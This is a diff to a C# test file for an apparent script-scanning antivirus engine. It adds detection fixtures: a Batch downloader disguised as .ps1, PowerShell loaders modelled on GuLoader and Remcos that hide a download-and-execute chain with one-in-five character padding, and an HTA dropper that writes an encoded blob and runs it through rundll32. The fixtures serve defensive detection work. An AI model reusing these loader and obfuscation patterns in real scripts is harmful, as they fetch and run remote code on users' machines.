@@ -126,6 +126,88 @@ internal static class ScriptBrainTests
         var replaced = ScriptBrain.Examine("$a = 'NeXXXw-ObjXXXect' -replace 'XXX',''\r\n", ".ps1");
         truth("Déplieur : -replace (PowerShell)", replaced.Unfold.Normalized.Contains("New-Object", StringComparison.Ordinal), "texte rétabli");
 
+        // 8. Fichier de commandes Batch nommé « .ps1 » (type annoncé faux) : télécharge une archive, la décompresse dans un dossier
+        //    de l'utilisateur, puis lance le programme qu'elle contient. Lu dans son vrai langage.
+        string kong = "@echo off\r\n" +
+                      "for /f \"tokens=3\" %%a in ('reg query \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Shell Folders\" /v \"Local AppData\" ^| find \"REG_\"') do set d=%%a\r\n" +
+                      "cd /d \"%d%\" || exit /b 1\r\n" + S("cu", "rl -s -L -o pkg.zip ", url, "pkg.zip\r\n") +
+                      "if errorlevel 1 (echo dl fail>>r.log & exit /b 1)\r\n" + S("ta", "r -xf pkg.zip\r\n") + "if not exist vclreg.exe exit /b 1\r\n" +
+                      S("sta", "rt \"\" vclreg.exe\r\n");
+        truth("Déplieur : Batch déguisé en .ps1 lu comme du Batch", ScriptUnfolder.Detect(kong, ".ps1") == ScriptLanguage.Batch, "langage d'après le contenu");
+        // Sans contexte, alerte (70) : un fichier de commandes peut installer un outil honnête. Arrivé d'Internet (marque du Web,
+        // +10), il atteint le seuil d'arrêt (80) : c'est le cas réel.
+        var kongScan = Scan(kong, "correctif.ps1");
+        truth($"Cerveau scripts : Batch déguisé qui télécharge, décompresse et lance ({kongScan.Score})",
+            kongScan.Score >= 70 && kongScan.Score + 10 >= o.MaliciousThreshold && kongScan.Findings.Any(f => f.RuleId == ScriptBrain.RuleId),
+            "signalé dès l'arrivée, arrêté s'il vient d'Internet");
+
+        // 9. Batch qui lance PowerShell sans fenêtre avec un script où chaque mot utile est noyé dans des lettres parasites
+        //    (un caractère gardé sur cinq), comme les chargeurs GuLoader et Remcos.
+        static string Stride(string clear)
+        {
+            var sb = new StringBuilder("qzkw");
+            foreach (char ch in clear)
+            {
+                sb.Append(ch).Append("xqvz");
+            }
+
+            return sb.ToString();
+        }
+
+        string strided = "function Plsening ($Dossers) { $Stamtavle = 4; do { $Dagudflugts += $Dossers[$Stamtavle]; $Stamtavle += 5 } until (!$Dossers[$Stamtavle]); $Dagudflugts }; " +
+                         "$Kommando = Plsening '" + Stride(S("i", "ex")) + "'; $arb = New-Object -ComObject (Plsening '" + Stride(S("Msxml2.XML", "HTTP")) + "'); " +
+                         "$arb.open('GET', (Plsening '" + Stride(url + "Vesterbro.bin") + "'), $false); $arb.send(); .($Kommando) $arb.responseText";
+        Caught("Batch qui lance un PowerShell aux mots noyés", "@echo off\r\n" + S("start /min power", "shell.exe -windowstyle hid", "den \"") + strided + "\"\r\nexit\r\n",
+            "Remise.bat");
+        var decoded = ScriptBrain.Examine(strided.Replace("; ", ";\r\n", StringComparison.Ordinal), ".ps1");
+        truth("Déplieur : un caractère sur cinq (PowerShell)", decoded.Unfold.Techniques.Contains(ScriptUnfolder.TStride) &&
+                                                               decoded.Unfold.Normalized.Contains(url + "Vesterbro.bin", StringComparison.Ordinal), "adresse retrouvée");
+        string forLoop = "function Tyre ($Laks){ $Ord = ''; For ($Idx = 4; $Idx -lt $Laks.Length - 1; $Idx += 5) { $Ord = $Ord + $Laks.Substring($Idx, 1) }; $Ord }\r\n" +
+                         "$Bevis = Tyre '" + Stride(S("i", "ex")) + "'\r\n$Kilde = New-Object -ComObject (Tyre '" + Stride(S("Msxml2.XML", "HTTP")) + "')\r\n" +
+                         "$Kilde.open('GET', (Tyre '" + Stride(url + "k.bin") + "'), $false)\r\n$Kilde.send()\r\n& ($Bevis) $Kilde.responseText\r\n";
+        Caught("PowerShell aux mots noyés (Substring)", forLoop, "Faktura.ps1");
+
+        // 10. HTA qui transporte un gros contenu encodé (illisible, comme une charge chiffrée), le décode, l'enregistre puis le lance.
+        var noise = new byte[13_000];
+        new Random(7).NextBytes(noise);
+        string carrier = "<html><head><HTA:APPLICATION WINDOWSTATE=\"minimize\"/></head><body>\r\n<script language=\"VBScript\">\r\n" +
+                         "Dim d : d = \"" + Convert.ToBase64String(noise) + "\"\r\n" +
+                         S("Set x = CreateObject(\"Msxml2.DOM", "Document\").createElement(\"b\") : x.DataType = \"bin.", "base64\" : x.Text = d\r\n") +
+                         S("Set st = CreateObject(\"ADODB.Str", "eam\") : st.Type = 1 : st.Open : st.Write x.NodeTypedValue\r\n") +
+                         S("st.Save", "ToFile \"C:\\Users\\Public\\upd.dat\", 2\r\n") +
+                         S("CreateObject(\"WScr", "ipt.Shell\").Run \"rund", "ll32 C:\\Users\\Public\\upd.dat,Start\", 0\r\n") + "</script></body></html>\r\n";
+        Caught("HTA qui transporte un gros contenu encodé", carrier, "Avis.hta");
+
+        // Gestes ordinaires voisins : aucun avis.
+        Calm("Batch qui télécharge et décompresse un outil dans son dossier",
+            "@echo off\r\nsetlocal\r\ncd /d \"%~dp0\"\r\n" + S("cu", "rl -L -o tools.zip https://example.com/tools.zip\r\n") + "if errorlevel 1 exit /b 1\r\n" +
+            S("ta", "r -xf tools.zip\r\n") + "tools\\gen.exe --all\r\n" + S("sta", "rt \"\" tools\\viewer.exe\r\n"), "prepare.cmd");
+        Calm("installation PowerShell qui décompresse dans Temp",
+            "$zip = Join-Path $env:TEMP 'outil.zip'\r\nInvoke-WebRequest -Uri 'https://example.com/outil.zip' -OutFile $zip\r\n" +
+            "Expand-Archive -Path $zip -DestinationPath (Join-Path $env:TEMP 'outil') -Force\r\nStart-Process (Join-Path $env:TEMP 'outil\\setup.exe') -Wait\r\n",
+            "installer-outil.ps1");
+        Calm("PowerShell qui lit un texte hexadécimal par paires",
+            "function ConvertFrom-Hex ($Text) { $bytes = @(); for ($i = 0; $i -lt $Text.Length; $i += 2) { $bytes += [Convert]::ToByte($Text.Substring($i, 2), 16) }; $bytes }\r\n" +
+            "$b = ConvertFrom-Hex '48656c6c6f'\r\nWrite-Host ([Text.Encoding]::ASCII.GetString($b))\r\n", "hex.ps1");
+        truth("Déplieur : vrai PowerShell reste PowerShell", ScriptUnfolder.Detect("param($Path)\r\nif (-not (Test-Path $Path)) { exit 1 }\r\nGet-ChildItem $Path | ForEach-Object { $_.Name }\r\nexit 0\r\n", ".ps1") == ScriptLanguage.PowerShell,
+            "pas pris pour du Batch");
+
+        // Service Windows Installer : jamais gelé (il sert toutes les installations) ; un msiexec client, ou lancé par un faux
+        // services.exe, reste jugé comme les autres.
+        string sys32 = Environment.GetFolderPath(Environment.SpecialFolder.System);
+        var tracker = new Core.ProcessTracker(new TrustVerifier());
+        tracker.OnStart(900_001, 4, Path.Combine(sys32, "services.exe"), DateTime.UtcNow);
+        var msiService = tracker.OnStart(900_002, 900_001, Path.Combine(sys32, "msiexec.exe"), DateTime.UtcNow);
+        msiService.CommandLine = Path.Combine(sys32, "msiexec.exe") + " /V";
+        var msiClient = tracker.OnStart(900_003, 900_009, Path.Combine(sys32, "msiexec.exe"), DateTime.UtcNow);
+        msiClient.CommandLine = "\"" + Path.Combine(sys32, "msiexec.exe") + "\" /i \"C:\\Users\\Public\\paquet.msi\" /V";
+        tracker.OnStart(900_004, 900_009, Path.Combine(Path.GetTempPath(), "services.exe"), DateTime.UtcNow);
+        var msiFake = tracker.OnStart(900_005, 900_004, Path.Combine(sys32, "msiexec.exe"), DateTime.UtcNow);
+        msiFake.CommandLine = Path.Combine(sys32, "msiexec.exe") + " /qn";
+        truth("Service Windows Installer : jamais mis en pause", tracker.IsInstallerService(msiService) && tracker.IsCritical(msiService), "protégé");
+        truth("msiexec client (même avec /V à la fin) : jugé normalement", !tracker.IsInstallerService(msiClient) && !tracker.IsInstallerService(msiFake),
+            "pas confondu avec le service");
+
         // Scripts sains ordinaires : aucun avis.
         Calm("VBScript d'administration ordinaire",
             "Option Explicit\r\nDim sh, fso, msg\r\nSet sh = CreateObject(\"WScript.Shell\")\r\nSet fso = CreateObject(\"Scripting.FileSystemObject\")\r\n" +
